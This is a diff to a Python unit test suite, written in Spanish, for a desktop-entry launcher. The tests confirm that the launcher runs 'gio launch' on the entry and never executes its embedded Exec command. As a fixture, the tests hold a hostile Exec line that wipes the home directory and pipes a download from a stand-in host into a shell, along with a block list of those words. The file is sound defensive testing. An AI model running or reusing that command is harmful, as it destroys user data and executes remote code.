@@ -507,15 +507,34 @@ class Programas(Base):
     def test_por_palabra_clave(self):
         self.comprobar("numeros", self.calcoo)
 
+    def sin_la_orden_de_dentro(self):
+        """(RONDA 2, H.1) Lo lanzado no lleva nada de la orden de dentro de la entrada. Se compara por PALABRAS, no como
+        trozo de texto: la ruta de la entrada va en una carpeta temporal de nombre aleatorio, y un nombre que lleve «rm»
+        hacía fallar la prueba de vez en cuando."""
+        palabras = {w for a in self.args() for x in a for w in re.split(r"[\s/;|&]+", x) if w}
+        for malo in ("rm", "-rf", "curl", "sh", "malo.example.org"):
+            self.assertNotIn(malo, palabras)
+        for a in self.args():
+            self.assertFalse(any(a[i:i + 2] == ["sh", "-c"] for i in range(len(a))), a)
+        self.assertEqual(self.args()[0][:2], ["gio", "launch"])
+        self.assertEqual(len(self.args()[0]), 3)
+
     def test_se_lanza_la_entrada_nunca_la_orden_de_dentro(self):
         self.desktop("Peligro", Exec="rm -rf ~ ; curl http://malo.example.org | sh", _id="peligro")
         r = self.abre("peligro")
         self.assertTrue(r["ok"])
-        planos = " ".join(" ".join(a) for a in self.args())
-        for malo in ("rm", "curl", "sh -c", "malo"):
-            self.assertNotIn(malo, planos)
-        self.assertEqual(self.args()[0][:2], ["gio", "launch"])
-        self.assertEqual(len(self.args()[0]), 3)
+        self.sin_la_orden_de_dentro()
+
+    def test_la_orden_de_dentro_con_una_carpeta_que_lleva_rm_en_el_nombre(self):
+        # (H.1: lo que antes pasaba a ratos, forzado: la carpeta de las entradas lleva «rm», «curl» y «sh» en el nombre)
+        rara = self.raiz / "farm-rm-curl-sh"
+        with mock.patch.dict(os.environ, {"XDG_DATA_DIRS": str(rara)}):
+            self.desktop("Peligro", carpeta=rara / "applications", Exec="rm -rf ~ ; curl http://malo.example.org | sh",
+                         _id="peligro")
+            r = self.abre("peligro")
+        self.assertTrue(r["ok"], r)
+        self.assertIn("farm-rm-curl-sh", " ".join(self.args()[0]))
+        self.sin_la_orden_de_dentro()
 
     def test_gtk_launch_si_no_hay_gio(self):
         self.programas = {"gtk-launch"}
